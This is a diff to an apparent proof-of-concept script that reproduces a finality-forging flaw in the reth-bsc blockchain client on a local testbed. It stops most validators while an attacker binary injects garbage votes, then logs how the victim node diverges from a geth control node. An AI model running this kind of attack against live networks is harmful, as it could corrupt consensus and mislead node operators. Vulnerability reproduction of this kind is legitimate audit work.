@@ -7,7 +7,7 @@
 #            --network host) + attacker Go (host binary). Semua di 127.0.0.1.
 # Artefak  : poc-attack/audit-out/
 # Usage    : ./poc.sh | ./poc.sh clean
-# Exit     : 0 = premature finality terforge | 3 = tidak teramati | 1 = setup gagal
+# Exit     : 0 = premature finality + divergensi jaringan | 3 = tidak teramati | 1 = setup gagal
 # Override : RETH_SRC, RETH_BIN, DEPLOY_DIR, GENESIS_JSON, VALIDATOR_ENODE, QUORUM,
 #            VICTIM_RPC_PORT, ATTACK_PORT, OBSERVE/CONTROL/ATTACK/PERSIST_HEADS,
 #            RETH_FORCE_DOCKER=1, CLUSTER_RESET=1
@@ -528,7 +528,6 @@ func main() {
     fmt.Println("ATTACKER STARTED")
     log.Root().SetHandler(log.StreamHandler(os.Stderr, log.TerminalFormat(false)))
     fmt.Println("ENODE:", enode)
-    fmt.Println("ENODE:", enode)
 
     inj := &injector{
         forgedAttack:  map[[48]byte]bool{},
@@ -654,25 +653,32 @@ fi
 ensure_genesis_surgery() {
   [ -f "$DEPLOY_DIR/bsc_cluster.sh" ] || return 0
   cat > "$DEPLOY_DIR/genesis_surgery.py" <<'SURGEOF'
-import json, os, re, sys, time
+import json, os, sys, time
 p = sys.argv[1]
-deploy = os.path.dirname(os.path.dirname(os.path.abspath(p)))
-g = json.load(open(p)); cfg = g.setdefault("config", {})
-ft = None
+mode = os.environ.get("POC_SURGERY_MODE", "-plato")
+g = json.load(open(p)); c = g.setdefault("config", {})
+t = g.get("timestamp", 0)
 try:
-    m = re.search(r"passedHardforkTime\s+(\d+)",
-                  open(os.path.join(deploy, ".local/node0/hardforkTime.txt")).read())
-    if m: ft = int(m.group(1))
+    ts = int(t, 0) if isinstance(t, str) else int(t)
 except Exception:
-    pass
-if ft is None: ft = int(time.time()) + 40
-for k in list(cfg.keys()):
+    ts = 0
+# v6: ft harus future relatif thd SELURUH run (wall clock), bukan ts template.
+# Empirik 08:39 & 16:48: ft lampau -> time-fork aktif sejak blok awal ->
+# fork ID geth vs reth divergen -> victim 0 peers tanpa WARN.
+ft = int(time.time()) + 7200
+for k in list(c.keys()):
     if k.endswith("Time"):
-        cfg[k] = 0
+        c[k] = ft
+for f in [x.strip() for x in mode.split(",") if x.strip()]:
+    if f.startswith("-"):
+        c.pop(f[1:] + "Time", None)
+    else:
+        c[f + "Time"] = 0
 json.dump(g, open(p, "w"), indent=2)
-open(os.path.join(deploy, ".genesis-surgery-v5only"), "w").write(str(ft))
-print("[genesis_surgery v5only] ft=%d" % ft)
-
+_b8 = ("berlinBlock", "londonBlock", "hertzBlock", "hertzfixBlock", "pragueBlock")
+for _i, k in enumerate(_b8):
+    c[k] = 1000000 + _i
+print("[surgery v9] mode=%r ft=%d (wall+7200) block8group=1M" % (mode, ft))
 SURGEOF
   if ! grep -q "patch_genesis_for_reth" "$DEPLOY_DIR/bsc_cluster.sh"; then
     python3 - "$DEPLOY_DIR/bsc_cluster.sh" <<'INJEOF'
@@ -692,6 +698,11 @@ fix_node_deploy() {
   [ -f "$DEPLOY_DIR/bsc_cluster.sh" ] || return 0
   # (1) first-run: 'xargs kill' tanpa PID -> usage error -> set -e mati
   sed -i 's/xargs kill/xargs -r kill/' "$DEPLOY_DIR/bsc_cluster.sh"
+  # v9: fork-time override RUNTIME (start_node --override.*) -> future.
+  # Bukti diag: flag = init+30s; blok 8/9/10 sub-detik = maxwell/fermi aktif
+  # (ms-timestamp + interval 1.5s) -> stall blok-9 & divergensi fork-ID.
+  grep -q 'PASSED_FORK_DELAY} + 7200' "$DEPLOY_DIR/bsc_cluster.sh" || \
+    sed -i 's|passedHardforkTime=$(expr $(date +%s) + ${PASSED_FORK_DELAY})|passedHardforkTime=$(expr $(date +%s) + ${PASSED_FORK_DELAY} + 7200)|' "$DEPLOY_DIR/bsc_cluster.sh"
   # (2) forge versi baru gagal checkout forge-std v1.7.3 (submodule ds-test) -> git clone manual
   sed -i 's|forge install --no-git foundry-rs/forge-std@v1.7.3|git clone --depth 1 --branch v1.7.3 https://github.com/foundry-rs/forge-std lib/forge-std|' "$DEPLOY_DIR/bsc_cluster.sh"
   # (3) bin/geth tidak dibundel di repo -> build dari source saat reset
@@ -706,13 +717,227 @@ echo "[2/9] node-deploy: install deps + build create-validator..."
 ( pip3 install -r "$DEPLOY_DIR/requirements.txt" ) >"$OUT/deploy-prereq.log" 2>&1 || echo "    WARN: pip3 install gagal — lihat $OUT/deploy-prereq.log"
 ( cd "$DEPLOY_DIR/create-validator" && go build ) >>"$OUT/deploy-prereq.log" 2>&1 || echo "    WARN: build create-validator gagal (non-fatal)"
 
-if [ -z "${CLUSTER_RESET:-}" ] && pgrep -f "node-deploy/.local/node" >/dev/null 2>&1 && [ -f "$DEPLOY_DIR/genesis/genesis.json" ] && [ -f "$DEPLOY_DIR/.genesis-surgery-v5only" ]; then
-  echo "    Validator cluster sudah berjalan + genesis ada — SKIP reset (force ulang: CLUSTER_RESET=1)"
-else
-  echo "    bsc_cluster.sh reset — genesis + build geth + start 3 validator (15-40 menit pertama kali)..."
+# helper RPC cluster (dipakai [2/9] & [2c/9])
+m_rpc_up() { curl -s -m 2 -X POST -H 'Content-Type: application/json' \
+  --data '{"jsonrpc":"2.0","method":"eth_blockNumber","params":[],"id":1}' \
+  http://127.0.0.1:8545 2>/dev/null | grep -q '"result"'; }
+m_blk0() { rpc_raw '{"jsonrpc":"2.0","method":"eth_getBlockByNumber","params":["0x0",false],"id":1}' \
+  http://127.0.0.1:8545 | jq -r '.result.hash // empty'; }
+
+if [ ! -f "$DEPLOY_DIR/genesis/genesis.json" ]; then
+  echo "    genesis template belum ada — reset awal (15-40 menit pertama kali)..."
+  export POC_SURGERY_MODE="-plato"
   ( cd "$DEPLOY_DIR" && bash ./bsc_cluster.sh reset ) >"$OUT/deploy-reset.log" 2>&1 \
     || { echo "FATAL: bsc_cluster.sh reset gagal — tail log:"; tail -30 "$OUT/deploy-reset.log"; exit 1; }
+  for i in $(seq 1 90); do m_rpc_up && break; sleep 2; done
+  m_rpc_up && printf '%s %s\n' "-plato" "$(m_blk0)" > "$DEPLOY_DIR/.cluster-ok-v9"
+else
+  echo "    genesis template ada — kalibrasi hash dulu ([2b/9]); reset hanya bila perlu ([2c/9])"
 fi
+
+# ---------------------------------------------------------------- [2b/9] GENESIS CALIBRATION v5
+# v4: 'reth=?' = probe RUSAK (discv5 AddrInUse di UDP 39998 FIXED), bukan
+# divergensi. v5: port p2p/disc DINAMIS ACAK + flag identik victim asli +
+# cleanup sisa container + dump 'ss' saat gagal.
+# INSIGHT: aktivasi plato reth-bsc BERBASIS BLOCK (is_plato_active_at_block
+# di get_finalized_number_and_hash & pre_execution.rs); template sudah punya
+# platoBlock:7 → plato TIDAK memengaruhi hash genesis. Divergensi all-zero
+# (0x61ca) berasal dari shanghai/cancun/prague=0. Kandidat utama '-plato'
+# = replika persis config run 07:08 yang dulu MATCH.
+echo "[2b/9] Genesis calibration v5..."
+docker rm -f reth-probe reth-victim >/dev/null 2>&1 || true  # sisa run lama
+UG_GETH="$DEPLOY_DIR/bin/geth"
+[ -x "$UG_GETH" ] || UG_GETH="$(find "$DEPLOY_DIR" -maxdepth 4 -type f -name geth -perm -u+x 2>/dev/null | head -n1)"
+{ [ -n "${UG_GETH:-}" ] && [ -x "$UG_GETH" ]; } || UG_GETH="$(command -v geth || true)"
+[ -n "${UG_GETH:-}" ] && [ -x "$UG_GETH" ] || { echo "FATAL: binary geth tidak ditemukan"; exit 1; }
+echo "    geth: $UG_GETH"
+
+if [ -z "$RETH_BIN" ] && ! docker image inspect "$VICTIM_IMAGE" >/dev/null 2>&1; then
+  echo "    build image reth (sekali; log: $OUT/victim-build.log)..."
+  if ! grep -q "^poc-attack" "$RETH_SRC/.dockerignore" 2>/dev/null; then
+    printf '\n# --- poc.sh ---\npoc-attack\ntarget\n.git\ndist\ndiag\n' >> "$RETH_SRC/.dockerignore"
+  fi
+  docker build -t "$VICTIM_IMAGE" --build-arg BUILD_PROFILE=release \
+    --build-arg FEATURES="${RETH_FEATURES:-jemalloc,asm-keccak}" \
+    "$RETH_SRC" >"$OUT/victim-build.log" 2>&1 \
+    || { echo "FATAL: build docker reth gagal — lihat $OUT/victim-build.log"; exit 1; }
+fi
+
+m_rpc_up() { curl -s -m 2 -X POST -H 'Content-Type: application/json' \
+  --data '{"jsonrpc":"2.0","method":"eth_blockNumber","params":[],"id":1}' \
+  http://127.0.0.1:8545 2>/dev/null | grep -q '"result"'; }
+m_blk0() { rpc_raw '{"jsonrpc":"2.0","method":"eth_getBlockByNumber","params":["0x0",false],"id":1}' \
+  http://127.0.0.1:8545 | jq -r '.result.hash // empty'; }
+
+geth_probe() { # $1=file genesis -> echo hash
+  local gd; gd="$WORKDIR/probe-geth-data"; rm -rf "$gd"; mkdir -p "$gd"
+  "$UG_GETH" init --datadir "$gd" "$1" 2>&1 \
+    | grep -oP 'Successfully wrote genesis state\s+hash=\K0x[0-9a-f]+' | head -n1
+  rm -rf "$gd"
+}
+
+reth_probe() { # $1=file genesis -> echo hash; kosong = gagal (lihat probe-reth-crash.log)
+  local gf="$1" pp p2p disc h i running
+  docker rm -f reth-probe >/dev/null 2>&1
+  pp=8599; while port_busy "$pp"; do pp=$((pp+1)); done
+  p2p=$((20000 + RANDOM % 20000)); while port_busy "$p2p"; do p2p=$((20000 + RANDOM % 20000)); done
+  disc=$((p2p + 1))
+  rm -f "$OUT/probe-reth-crash.log"
+  PROBE_PID=""
+  if [ -n "$RETH_BIN" ]; then
+    rm -rf "$WORKDIR/probe-reth-data"; mkdir -p "$WORKDIR/probe-reth-data"
+    RUST_LOG=error nohup "$RETH_BIN" node --chain "$gf" --datadir "$WORKDIR/probe-reth-data" \
+      --port "$p2p" --discovery.port "$disc" --nat none \
+      --http --http.addr 127.0.0.1 --http.port "$pp" --http.api eth \
+      >"$OUT/probe-reth.log" 2>&1 &
+    PROBE_PID=$!
+  else
+    docker run -d --name reth-probe --network host \
+      -v "$gf":/genesis.json:ro -e RUST_LOG=error \
+      "$VICTIM_IMAGE" node --chain /genesis.json --datadir /probe-data \
+      --port "$p2p" --discovery.port "$disc" --nat none \
+      --http --http.addr 127.0.0.1 --http.port "$pp" --http.api eth \
+      >"$OUT/probe-reth.log" 2>&1 || { echo ""; return 1; }
+  fi
+  h=""
+  for i in $(seq 1 180); do
+    h=$(rpc_raw '{"jsonrpc":"2.0","method":"eth_getBlockByNumber","params":["0x0",false],"id":1}' \
+      "http://127.0.0.1:$pp" | jq -r '.result.hash // empty')
+    [ -n "$h" ] && break
+    if [ -n "$PROBE_PID" ]; then
+      kill -0 "$PROBE_PID" 2>/dev/null || break
+    else
+      running=$(docker inspect -f '{{.State.Running}}' reth-probe 2>/dev/null)
+      [ "$running" = "true" ] || break
+    fi
+    sleep 0.5
+  done
+  if [ -z "$h" ]; then
+    { echo "=== probe reth GAGAL: $gf (rpc=$pp p2p=$p2p disc=$disc) ==="
+      echo "--- docker ps -a:"; docker ps -a --format '{{.Names}}  {{.Status}}' 2>&1 | head -n 15
+      echo "--- ss -lunp (UDP):"; ss -lunp 2>/dev/null | head -n 30
+      echo "--- ss -ltnp (TCP port probe):"; ss -ltnp 2>/dev/null | grep -E ":($p2p|$pp)\b" || echo "(tidak ada)"
+      echo "--- probe-reth.log:"; tail -n 20 "$OUT/probe-reth.log" 2>/dev/null
+      echo "--- docker logs reth-probe:"; docker logs reth-probe 2>&1 | tail -n 40
+      echo "--- state:"; docker inspect -f '{{.State.Status}} exit={{.State.ExitCode}} err={{.State.Error}}' reth-probe 2>&1
+    } > "$OUT/probe-reth-crash.log" 2>&1
+  fi
+  [ -n "$PROBE_PID" ] && kill "$PROBE_PID" 2>/dev/null
+  docker rm -f reth-probe >/dev/null 2>&1
+  echo "$h"
+}
+
+CAL_LOG="$OUT/genesis-calibration.log"; : > "$CAL_LOG"
+
+# SANITY (mode ""): semua Time=ft. Harus MATCH — reth=? berarti probe rusak.
+SC="$WORKDIR/sanity.json"
+cp "$DEPLOY_DIR/genesis/genesis.json" "$SC"
+POC_SURGERY_MODE="" python3 "$DEPLOY_DIR/genesis_surgery.py" "$SC" >>"$CAL_LOG" 2>&1
+SHG=$(geth_probe "$SC"); SHR=$(reth_probe "$SC"); rm -f "$SC"
+printf '    %-18s geth=%s reth=%s\n' "SANITY:none" "${SHG:-?}" "${SHR:-?}" | tee -a "$CAL_LOG"
+if [ -z "$SHR" ]; then
+  echo "FATAL: probe reth tidak menjawab utk sanity — PROBE rusak, bukan divergensi."
+  echo "  Kirim: $OUT/probe-reth-crash.log"; exit 1
+fi
+if [ "$SHG" != "$SHR" ]; then
+  echo "FATAL: sanity diverge (geth=$SHG reth=$SHR) — kirim $CAL_LOG"; exit 1
+fi
+echo "    sanity OK — probe sehat (baseline: $SHG)"
+
+# Kandidat: '-plato' duluan (replika 07:08 — diprediksi MATCH, plato aktif via platoBlock:7)
+WINNER=""
+for CAND in "-plato" "plato" "plato,ramanujan"; do
+  CP="$WORKDIR/cand.json"
+  cp "$DEPLOY_DIR/genesis/genesis.json" "$CP"
+  POC_SURGERY_MODE="$CAND" python3 "$DEPLOY_DIR/genesis_surgery.py" "$CP" >>"$CAL_LOG" 2>&1 \
+    || { rm -f "$CP"; printf '    %-18s surgery GAGAL\n' "$CAND" | tee -a "$CAL_LOG"; continue; }
+  HG=$(geth_probe "$CP"); HR=$(reth_probe "$CP"); rm -f "$CP"
+  VERD="diverge"; { [ -n "$HG" ] && [ "$HG" = "$HR" ]; } && VERD="MATCH"
+  printf '    %-18s geth=%s reth=%s  %s\n' "$CAND" "${HG:-?}" "${HR:-?}" "$VERD" | tee -a "$CAL_LOG"
+  [ "$VERD" = "MATCH" ] && { WINNER="$CAND"; break; }
+done
+[ -n "$WINNER" ] || { echo "FATAL: tidak ada kandidat match — kirim $CAL_LOG + probe-reth-crash.log"; exit 1; }
+echo "    WINNER: $WINNER"
+
+# ---------------------------------------------------------------- [2c/9] CLUSTER ENSURE
+echo "[2c/9] Cluster ensure (winner=$WINNER)..."
+MARK="$DEPLOY_DIR/.cluster-ok-v9"
+if [[ "$WINNER" == -* ]]; then EXPECT_PT="null"; else EXPECT_PT="0"; fi
+NEED=0
+[ -n "${CLUSTER_RESET:-}" ] && NEED=1
+m_rpc_up || NEED=1
+if [ -f "$MARK" ]; then
+  read -r MW MH < "$MARK" 2>/dev/null || MW=""
+  [ "$MW" = "$WINNER" ] || NEED=1
+  if m_rpc_up && [ -n "${MH:-}" ]; then [ "$(m_blk0)" != "$MH" ] && NEED=1; fi
+else
+  NEED=1
+fi
+if [ "$NEED" = "1" ]; then
+  echo "    reset cluster (surgery mode=$WINNER)..."
+  pkill -f 'node-deploy/.local/node' 2>/dev/null || true
+  pkill -f 'node-deploy/bin/geth' 2>/dev/null || true
+  sleep 2
+  POC_SURGERY_MODE="$WINNER" python3 "$DEPLOY_DIR/genesis_surgery.py" \
+    "$DEPLOY_DIR/genesis/genesis.json" >/dev/null 2>&1 || true
+  export POC_SURGERY_MODE="$WINNER"
+  ( cd "$DEPLOY_DIR" && bash ./bsc_cluster.sh reset ) >"$OUT/deploy-reset.log" 2>&1 \
+    || { echo "FATAL: reset gagal — tail:"; tail -30 "$OUT/deploy-reset.log"; exit 1; }
+  UGOK=0
+  for i in $(seq 1 120); do m_rpc_up && { UGOK=1; break; }; sleep 2; done
+  [ "$UGOK" = "1" ] || { echo "FATAL: cluster tidak bangkit — kirim $OUT/deploy-reset.log"; exit 1; }
+  UGH=-1
+  for i in $(seq 1 60); do
+    UGH=$(jnum "http://127.0.0.1:8545" latest)
+    [ "$UGH" -ge 8 ] 2>/dev/null && break
+    sleep 2
+  done
+  if ! [ "$UGH" -ge 8 ] 2>/dev/null; then
+    echo "FATAL: validator tidak menambang (head=$UGH setelah 120s) — kirim $OUT/deploy-reset.log"; exit 1
+  fi
+  UG_DIRTY=-1; UG_DWHAT=""; UG_LIST="$(seq 1 12)"
+  [ "$UGH" -gt 12 ] && UG_LIST="$UG_LIST $UGH"
+  for bn in $UG_LIST; do
+    bhex=$(printf '0x%x' "$bn")
+    bw=$(rpc_raw "{\"jsonrpc\":\"2.0\",\"method\":\"eth_getBlockByNumber\",\"params\":[\"$bhex\",false],\"id\":1}" \
+      "http://127.0.0.1:8545" | jq -r '.result | if . == null then "" elif (.withdrawals | type) == "array" then "withdrawals" elif ((.blobGasUsed // .excessBlobGas) != null) then "blob" else "clean" end' 2>/dev/null)
+    if [ -n "$bw" ] && [ "$bw" != "clean" ]; then UG_DIRTY=$bn; UG_DWHAT="$bw"; break; fi
+  done
+  if [ "$UG_DIRTY" -ge 0 ] 2>/dev/null; then
+    echo "FATAL: field post-merge ($UG_DWHAT) muncul mulai blok $UG_DIRTY — transisi mid-chain masih aktif."
+    echo "  Sumber: block-fork (cek surgery block8group) atau --override time (cek nilai flag)."
+    echo "  Kirim: ps -eo args | grep -F config.toml | grep -v grep  +  jq -c '.config' $DEPLOY_DIR/genesis/genesis.json"
+    exit 1
+  fi
+  echo "    validator: mining OK (head=$UGH), blok 1..12 PRE-FT (clean) — tanpa transisi mid-chain"
+  MH=$(m_blk0)
+  PT=$(jq -r '.config.platoTime // "null"' "$DEPLOY_DIR/genesis/genesis.json")
+  HG2=$(geth_probe "$DEPLOY_DIR/genesis/genesis.json")
+  if [ "$PT" != "$EXPECT_PT" ] || [ "$HG2" != "$MH" ]; then
+    echo "FATAL: surgery tak konsisten dgn chain (platoTime=$PT expect=$EXPECT_PT tpl=$HG2 chain=$MH)."
+    echo "  Kirim: grep -n 'patch_genesis_for_reth\|prepare_config\|init' $DEPLOY_DIR/bsc_cluster.sh | head -30"
+    exit 1
+  fi
+  printf '%s %s\n' "$WINNER" "$MH" > "$MARK"
+  echo "    cluster OK: genesis=$MH head=$UGH platoTime=$PT (winner=$WINNER)"
+else
+  echo "    cluster sesuai (marker: $(cat "$MARK")) — skip reset"
+fi
+# v9: flag --override.<forktime> SELALU ada (start_node menyetelnya);
+# yang dicek NILAINYA — tidak boleh <= sekarang.
+UG_NOW=$(date +%s)
+UG_PAST=$(ps -eo args 2>/dev/null | grep -F 'config.toml' | grep -v grep \
+  | grep -oE -- '--override\.(passedforktime|lorentz|maxwell|fermi|osaka|mendel|pasteur) [0-9]+' \
+  | awk -v now="$UG_NOW" '$2 <= now {print}' | head -n 3)
+if [ -n "$UG_PAST" ]; then
+  echo "FATAL: --override fork-time masa lalu masih aktif:"; echo "$UG_PAST"
+  echo "  (sed hardforkTime +7200 tidak diterapkan?) — kirim: ps -eo args | grep -F config.toml | grep -v grep"
+  exit 1
+fi
+echo "    flag check OK — semua --override fork-time future"
+
+GENESIS_JSON="$DEPLOY_DIR/genesis/genesis.json"
+echo "    PIN victim genesis: $GENESIS_JSON"
 
 # ---------------------------------------------------------------- [3/9] discovery adaptif
 echo "[3/9] Discovery: genesis + enode validator + quorum..."
@@ -776,7 +1001,7 @@ echo "    victim RPC: $VICTIM_RPC (victim p2p 30403, attacker p2p $ATTACK_PORT)"
 
 TRUSTED=()
 for e in "${ENODES[@]}"; do TRUSTED+=(--trusted-peers "$e"); done
-RUST_LOG_VAL="info,net=debug,bsc_protocol=debug,bsc::vote_pool=trace,bsc::block_import=debug,bsc::registry=debug"
+RUST_LOG_VAL="info,net=debug,net::eth-wire=debug,net::session=debug,bsc_protocol=debug,bsc::vote_pool=trace,bsc::block_import=debug,bsc::registry=debug"
 
 # ---------------------------------------------------------------- [4/9] victim start
 echo "[4/9] Start VICTIM (reth-bsc)..."
@@ -825,7 +1050,8 @@ done
 GH2=$(rpc_raw '{"jsonrpc":"2.0","method":"eth_getBlockByNumber","params":["0x0",false],"id":1}' "http://127.0.0.1:8545" | jq -r '.result.hash // empty')
 if [ -n "$GH1" ] && [ -n "$GH2" ] && [ "$GH1" != "$GH2" ]; then
   echo "FATAL: genesis mismatch victim=$GH1 miner=$GH2 — genesis berubah tanpa reset."
-  echo "  Fix: ./poc.sh clean && pkill -af 'node-deploy/.local/node'; CLUSTER_RESET=1 ./poc.sh"
+  echo "  Jalankan ulang ./poc.sh (fase [2b] re-konvergensi otomatis).
+  Berulang? kirim audit-out/genesis-calibration.log + deploy-reset.log + jq -c '.config' poc-attack/node-deploy/genesis/genesis.json"
   exit 1
 fi
 echo "    genesis hash match: $GH1"
@@ -846,6 +1072,17 @@ done
   else docker logs "$VICTIM_CTR" 2>&1 | tail -40; fi
   echo "--- net_peerCount:"
   rpc_raw '{"jsonrpc":"2.0","method":"net_peerCount","params":[],"id":1}' "$VICTIM_RPC"; echo
+  echo "--- validator(8545) head/peers/post-merge:"
+  rpc_raw '{"jsonrpc":"2.0","method":"eth_blockNumber","params":[],"id":1}' "http://127.0.0.1:8545"; echo
+  rpc_raw '{"jsonrpc":"2.0","method":"net_peerCount","params":[],"id":1}' "http://127.0.0.1:8545"; echo
+  rpc_raw '{"jsonrpc":"2.0","method":"eth_getBlockByNumber","params":["latest",false],"id":1}' "http://127.0.0.1:8545" \
+    | jq -r '.result | if (.withdrawals | type) == "array" then "post-merge AKTIF (fork-ID divergen!)" else "clean" end' 2>/dev/null
+  echo "--- victim log (disconnect/status/forkid):"
+  if [ -n "$VICTIM_PID" ] && [ -f "$OUT/victim.log" ]; then
+    grep -iE 'disconnect|fork.?id|useless|banned|removing|status' "$OUT/victim.log" | tail -30
+  else
+    docker logs "$VICTIM_CTR" 2>&1 | grep -iE 'disconnect|fork.?id|useless|banned|removing|status' | tail -30
+  fi
   echo "--- genesis hash victim vs miner(8545):"
   rpc_raw '{"jsonrpc":"2.0","method":"eth_getBlockByNumber","params":["0x0",false],"id":1}' "$VICTIM_RPC" | jq -r '.result.hash // "null"'
   rpc_raw '{"jsonrpc":"2.0","method":"eth_getBlockByNumber","params":["0x0",false],"id":1}' "http://127.0.0.1:8545" | jq -r '.result.hash // "null"'
@@ -870,28 +1107,137 @@ else
 fi
 
 # ---------------------------------------------------------------- [7/9] BEFORE
+ATST=$(rpc_raw '{"jsonrpc":"2.0","method":"eth_getBlockByNumber","params":["latest",false],"id":1}' \
+  "http://127.0.0.1:8545" | python3 -c "
+import sys,json
+try:
+    r=json.load(sys.stdin).get('result') or {}
+    e=r.get('extraData','')
+    print((len(e)-2)//2)
+except Exception:
+    print(-1)" 2>/dev/null || echo -1)
+echo "    attestation: extraData blok latest validator = ${ATST}B (>~250 = attestation ada; <160 = validator tanpa vote-keys)"
+
 echo "[7/9] BEFORE snapshot:"
 for i in 1 2 3; do
   rpc_raw '{"jsonrpc":"2.0","method":"eth_getBlockByNumber","params":["finalized",false],"id":1}' "$VICTIM_RPC" | tee -a "$OUT/before-finalized.jsonl"; echo
   sleep 2
 done
 
-# ---------------------------------------------------------------- [8/9] ATTACKER (5 fase)
-echo "[8/9] Jalankan ATTACKER (OBSERVE -> CONTROL -> ATTACK -> PERSIST -> FORENSIC)..."
-VICTIM_RPC="$VICTIM_RPC" \
-ADVERTISE_IP=127.0.0.1 \
-LISTEN_PORT="$ATTACK_PORT" \
-QUORUM="$QUORUM" \
-OBSERVE_HEADS="${OBSERVE_HEADS:-6}" \
-CONTROL_HEADS="${CONTROL_HEADS:-3}" \
-ATTACK_HEADS="${ATTACK_HEADS:-6}" \
-PERSIST_HEADS="${PERSIST_HEADS:-8}" \
-"$ATTACKER_BIN" 2>&1 | tee "$OUT/attack-transcript.log"
-ARC=${PIPESTATUS[0]}
+# ---------------------------------------------------------------- [8/9] OUTAGE ORCHESTRATION
+# Skenario realistis (pernah terjadi di BSC): 2/3 validator down -> quorum
+# organik hilang -> seluruh jaringan geth membekukan finality. Victim reth
+# tetap memajukan finalized dari vote garbage attacker -> DIVERGENSI vs node
+# kontrol geth. Ini satu-satunya jendela forge: blok solo PERTAMA pasca-outage
+# (attestation pra-kematian menaikkan justified ke head-1; vote organik utk
+# head baru = 1 < quorum; garbage melengkapi hitungan).
+echo "[8/9] Outage orchestration: fullnode kontrol (geth) + attacker + stop 2/3 validator..."
+TL="$OUT/outage-timeline.log"; : > "$TL"
+
+echo "    [8a] start node kontrol geth (bsc_fullnode.sh reset 0 full)..."
+( cd "$DEPLOY_DIR" && bash ./bsc_fullnode.sh reset 0 full ) >"$OUT/fullnode.log" 2>&1 \
+  || { echo "FATAL: bsc_fullnode.sh reset gagal — tail $OUT/fullnode.log:"; tail -10 "$OUT/fullnode.log"; exit 1; }
+CRPC=""
+for i in $(seq 1 90); do
+  for p in $(grep -rhoE '^HTTPPort *= *[0-9]+' "$DEPLOY_DIR"/.local/fullnode*/config.toml 2>/dev/null | grep -oE '[0-9]+$' | sort -u); do
+    if curl -s -m 2 -X POST -H 'Content-Type: application/json' \
+      --data '{"jsonrpc":"2.0","method":"eth_blockNumber","params":[],"id":1}' \
+      "http://127.0.0.1:$p" 2>/dev/null | grep -q '"result"'; then
+      CRPC="http://127.0.0.1:$p"; break 2
+    fi
+  done
+  sleep 2
+done
+[ -n "$CRPC" ] || { echo "FATAL: RPC fullnode kontrol tidak ditemukan (cek $OUT/fullnode.log)"; exit 1; }
+echo "    kontrol RPC: $CRPC"
+echo "    tunggu kontrol sync ke head victim..."
+SYNCED=0; CV=-1; VV=-1
+for i in $(seq 1 180); do
+  CV=$(jnum "$CRPC" latest); VV=$(jnum "$VICTIM_RPC" latest)
+  if [ "$CV" -ge "$VV" ] 2>/dev/null && [ "$VV" -ge 3 ] 2>/dev/null; then SYNCED=1; break; fi
+  sleep 2
+done
+[ "$SYNCED" = "1" ] || { echo "FATAL: kontrol tidak sync (head=$CV vs victim=$VV)"; exit 1; }
+echo "    kontrol synced (head=$CV)"
+
+# [8b] baseline parity finality (kedua node sehat, sama-sama organik)
+BF_V=$(jnum "$VICTIM_RPC" finalized); BF_C=$(jnum "$CRPC" finalized)
+for i in $(seq 1 60); do
+  [ "$BF_V" = "$BF_C" ] && [ "$BF_V" -gt 0 ] 2>/dev/null && break
+  sleep 2; BF_V=$(jnum "$VICTIM_RPC" finalized); BF_C=$(jnum "$CRPC" finalized)
+done
+echo "    [8b] baseline: victim_finalized=$BF_V control_finalized=$BF_C head=$VV"
+
+# [8c] attacker di background — inject tiap head baru, terus menerus
+echo "    [8c] attacker background (inject per head; sync-dump tiap reconnect = bukti ingestion+propagasi)..."
+ALOG="$OUT/attack-transcript.log"; : > "$ALOG"
+VICTIM_RPC="$VICTIM_RPC" ADVERTISE_IP=127.0.0.1 LISTEN_PORT="$ATTACK_PORT" \
+QUORUM="$QUORUM" OBSERVE_HEADS="${OBSERVE_HEADS:-2}" CONTROL_HEADS="${CONTROL_HEADS:-1}" \
+ATTACK_HEADS=100000 PERSIST_HEADS=1 \
+timeout 900 "$ATTACKER_BIN" >"$ALOG" 2>&1 &
+APID=$!
+FASE3=0
+for i in $(seq 1 240); do
+  grep -q 'FASE 3' "$ALOG" && { FASE3=1; break; }
+  kill -0 "$APID" 2>/dev/null || break
+  sleep 1
+done
+if [ "$FASE3" != "1" ]; then
+  echo "FATAL: attacker tidak mencapai FASE 3 — tail $ALOG:"; tail -20 "$ALOG"
+  kill "$APID" 2>/dev/null; exit 1
+fi
+echo "    FASE 3 aktif — attacker menyuntik tiap head baru"
+
+# [8d] OUTAGE: stop 2/3 validator; monitor divergensi per detik
+echo "    [8d] OUTAGE: stop validator idx1 & idx2 (node0 solo)..."
+echo "=== OUTAGE START $(date) ===" >> "$TL"
+( cd "$DEPLOY_DIR" && bash ./bsc_cluster.sh stop 1 >/dev/null 2>&1 || true; \
+                    bash ./bsc_cluster.sh stop 2 >/dev/null 2>&1 || true )
+DIV=0; MAXD=0; DIV_AT=""; AFTER=0; VH=-1
+for i in $(seq 1 180); do
+  VH=$(jnum "$VICTIM_RPC" latest); VF=$(jnum "$VICTIM_RPC" finalized)
+  CH=$(jnum "$CRPC" latest);     CF=$(jnum "$CRPC" finalized)
+  D=0
+  if [ "$VF" -ge 0 ] 2>/dev/null && [ "$CF" -ge 0 ] 2>/dev/null; then D=$((VF - CF)); fi
+  printf '%s head_v=%s fin_v=%s head_c=%s fin_c=%s delta=%s\n' "$(date +%H:%M:%S)" "$VH" "$VF" "$CH" "$CF" "$D" >> "$TL"
+  if [ "$D" -gt 0 ] 2>/dev/null; then
+    if [ "$DIV" = "0" ]; then
+      DIV=1; DIV_AT="$(date +%H:%M:%S)"
+      VFH=$(rpc_raw '{"jsonrpc":"2.0","method":"eth_getBlockByNumber","params":["finalized",false],"id":1}' "$VICTIM_RPC" | jq -r '.result.hash // "?"')
+      CFH=$(rpc_raw '{"jsonrpc":"2.0","method":"eth_getBlockByNumber","params":["finalized",false],"id":1}' "$CRPC" | jq -r '.result.hash // "?"')
+      echo "    >>> DIVERGENSI pertama: victim=$VF ($VFH) vs kontrol=$CF ($CFH) <<<" | tee -a "$TL"
+    fi
+    [ "$D" -gt "$MAXD" ] && MAXD=$D
+    AFTER=$((AFTER + 1))
+    [ "$AFTER" -ge 30 ] && break
+  fi
+  sleep 1
+done
+echo "=== OUTAGE END (monitor) $(date) ===" >> "$TL"
+
+# [8e] pemulihan + sampel pasca-outage
+echo "    [8e] pemulihan: start seluruh validator..."
+( cd "$DEPLOY_DIR" && bash ./bsc_cluster.sh start >/dev/null 2>&1 || true )
+for i in $(seq 1 90); do
+  m_rpc_up && { VH2=$(jnum "$VICTIM_RPC" latest); [ "$VH2" -gt "$VH" ] 2>/dev/null && break; }
+  sleep 2
+done
+sleep 25
+PF_V=$(jnum "$VICTIM_RPC" finalized); PF_C=$(jnum "$CRPC" finalized)
+kill "$APID" 2>/dev/null; wait "$APID" 2>/dev/null
+HITS=$(grep -o 'attacker_hits=[0-9]*' "$ALOG" | tail -1 | grep -oE '[0-9]+' || echo 0)
+
+ARC=3
